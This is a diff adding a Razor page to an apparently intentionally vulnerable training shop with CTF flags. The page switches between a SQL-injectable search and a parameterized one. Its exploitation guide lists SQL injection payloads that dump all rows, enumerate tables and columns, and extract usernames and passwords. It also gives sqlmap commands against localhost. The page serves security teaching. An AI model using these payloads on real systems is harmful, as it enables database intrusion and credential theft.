@@ -1,0 +1,204 @@
+@page
+@model SearchModel
+@{
+    ViewData["Title"] = "Product Search";
+}
+<!-- VULNERABILITY TYPE: Classic In-Band SQL Injection (string concatenation) -->
+
+<div class="row">
+    <div class="col-12">
+        <!-- Header -->
+        <div class="d-flex justify-content-between align-items-center mb-3">
+            <div>
+                <span class="vuln-type-badge classic">Classic In-Band SQLi</span>
+                <h2 class="mb-0"><i class="bi bi-search"></i> Product Search</h2>
+            </div>
+            <div class="btn-group" role="group">
+                <a href="/search?q=@Uri.EscapeDataString(Model.Q ?? "")&mode=vuln"
+                   class="btn @(Model.IsVulnMode ? "btn-danger" : "btn-outline-danger")">
+                    🔴 Vulnerable
+                </a>
+                <a href="/search?q=@Uri.EscapeDataString(Model.Q ?? "")&mode=secure"
+                   class="btn @(!Model.IsVulnMode ? "btn-success" : "btn-outline-success")">
+                    🟢 Secure
+                </a>
+            </div>
+        </div>
+
+        <!-- Mode alert -->
+        @if (Model.IsVulnMode)
+        {
+            <div class="alert alert-danger d-flex align-items-center" role="alert">
+                <i class="bi bi-bug-fill me-2 fs-5"></i>
+                <div>
+                    <strong>VULNERABLE MODE</strong> — Input is concatenated directly into SQL.
+                    Try: <span class="payload-code" title="click to copy">' OR '1'='1</span>
+                    or: <span class="payload-code">' UNION SELECT 1,FlagValue,3,4,5,6,7 FROM secret_flags--</span>
+                </div>
+            </div>
+        }
+        else
+        {
+            <div class="alert alert-success d-flex align-items-center" role="alert">
+                <i class="bi bi-shield-check me-2 fs-5"></i>
+                <div><strong>SECURE MODE</strong> — Uses parameterized query (@@Term). SQL injection is not possible.</div>
+            </div>
+        }
+
+        <!-- Search form -->
+        <div class="card bg-dark mb-4">
+            <div class="card-body">
+                <form method="get" action="/search">
+                    <input type="hidden" name="mode" value="@Model.Mode" />
+                    <div class="input-group">
+                        <span class="input-group-text bg-secondary text-light">
+                            <i class="bi bi-search"></i>
+                        </span>
+                        <input type="text"
+                               name="q"
+                               class="form-control form-control-lg bg-dark text-light border-secondary"
+                               value="@Model.Q"
+                               placeholder="Search products... (try: laptop, ' OR '1'='1)"
+                               autocomplete="off" />
+                        <button class="btn btn-warning fw-bold" type="submit">Search</button>
+                    </div>
+                    <div class="form-text text-muted mt-1">
+                        Hint: In vulnerable mode, the <code>q</code> parameter is injected directly into SQL.
+                    </div>
+                </form>
+            </div>
+        </div>
+
+        <!-- Error message (intentionally exposed in vuln mode) -->
+        @if (!string.IsNullOrEmpty(Model.ErrorMessage))
+        {
+            <div class="alert alert-warning">
+                <strong><i class="bi bi-exclamation-triangle"></i> Database Error (exposed in vulnerable mode):</strong>
+                <pre class="mt-2 mb-0 text-danger small">@Model.ErrorMessage</pre>
+            </div>
+        }
+
+        <!-- Results -->
+        @if (Model.Products.Any())
+        {
+            <h5 class="text-muted mb-3">
+                <i class="bi bi-table"></i> @Model.Products.Count result(s) for:
+                <code class="text-warning">@Model.Q</code>
+            </h5>
+            <div class="row row-cols-1 row-cols-md-3 g-3 mb-4">
+                @foreach (var p in Model.Products)
+                {
+                    <div class="col">
+                        <div class="card bg-dark border-secondary result-card h-100">
+                            <div class="card-body">
+                                <h5 class="card-title text-light">@p.Name</h5>
+                                <p class="card-text text-muted small">@p.Description</p>
+                                <p class="card-text">
+                                    <span class="badge bg-success fs-6">$@p.Price.ToString("F2")</span>
+                                    <span class="badge bg-secondary ms-1">Stock: @p.Stock</span>
+                                </p>
+                            </div>
+                            <div class="card-footer text-muted small">
+                                ID: @p.Id |
+                                <a href="/product?id=@p.Id&mode=@Model.Mode" class="text-info">View Details →</a>
+                            </div>
+                        </div>
+                    </div>
+                }
+            </div>
+        }
+        else if (!string.IsNullOrEmpty(Model.Q) && string.IsNullOrEmpty(Model.ErrorMessage))
+        {
+            <div class="alert alert-secondary">
+                <i class="bi bi-info-circle"></i> No products found for <code>@Model.Q</code>
+                @if (Model.IsVulnMode)
+                {
+                    <span>— in vulnerable mode this could be a false negative from a failed injection, or the query truly returned nothing.</span>
+                }
+            </div>
+        }
+
+        <!-- SQL query collapsible panel -->
+        @if (!string.IsNullOrEmpty(Model.LastSql))
+        {
+            <div class="accordion" id="sqlAccordion">
+                <div class="accordion-item">
+                    <h2 class="accordion-header">
+                        <button class="accordion-button collapsed" type="button"
+                                data-bs-toggle="collapse" data-bs-target="#sqlCollapse">
+                            <i class="bi bi-database-gear me-2"></i>
+                            Executed SQL Query
+                            @if (Model.IsVulnMode)
+                            {
+                                <span class="badge bg-danger ms-2">INJECTABLE</span>
+                            }
+                            else
+                            {
+                                <span class="badge bg-success ms-2">SAFE</span>
+                            }
+                        </button>
+                    </h2>
+                    <div id="sqlCollapse" class="accordion-collapse collapse">
+                        <div class="accordion-body p-0">
+                            <pre class="sql-panel sql-display mb-0"><code class="language-sql">@Model.LastSql</code></pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        }
+
+        <!-- Exploitation guide -->
+        <div class="card bg-dark border-warning mt-4">
+            <div class="card-header text-warning fw-bold">
+                <i class="bi bi-terminal"></i> Exploitation Guide — Classic SQLi
+            </div>
+            <div class="card-body">
+                <div class="row">
+                    <div class="col-md-6">
+                        <h6 class="text-light">Manual Payloads</h6>
+                        <table class="table table-dark table-sm">
+                            <thead><tr><th>Payload</th><th>Effect</th></tr></thead>
+                            <tbody>
+                                <tr>
+                                    <td><span class="payload-code">' OR '1'='1</span></td>
+                                    <td class="text-muted small">Dump all products</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">' UNION SELECT 1,table_name,3,4,5,6,7 FROM information_schema.tables--</span></td>
+                                    <td class="text-muted small">List all tables</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">' UNION SELECT 1,column_name,3,4,5,6,7 FROM information_schema.columns WHERE table_name='Users'--</span></td>
+                                    <td class="text-muted small">List Users columns</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">' UNION SELECT 1,Username+':'+Password,3,4,5,6,7 FROM Users--</span></td>
+                                    <td class="text-muted small">Dump credentials</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">' UNION SELECT 1,FlagValue,3,4,5,6,7 FROM secret_flags--</span></td>
+                                    <td class="text-muted small">Get CTF flags</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <div class="col-md-6">
+                        <h6 class="text-light">sqlmap</h6>
+                        <pre class="sql-panel small">sqlmap -u "http://localhost:8080/search?q=test&mode=vuln" \
+  --dbms=mssql \
+  --level=3 \
+  --risk=2 \
+  -p q \
+  --dbs
+
+# Dump a specific table:
+sqlmap -u "http://localhost:8080/search?q=test&mode=vuln" \
+  --dbms=mssql -p q \
+  -D VulnShopDB -T secret_flags --dump</pre>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+    </div>
+</div>
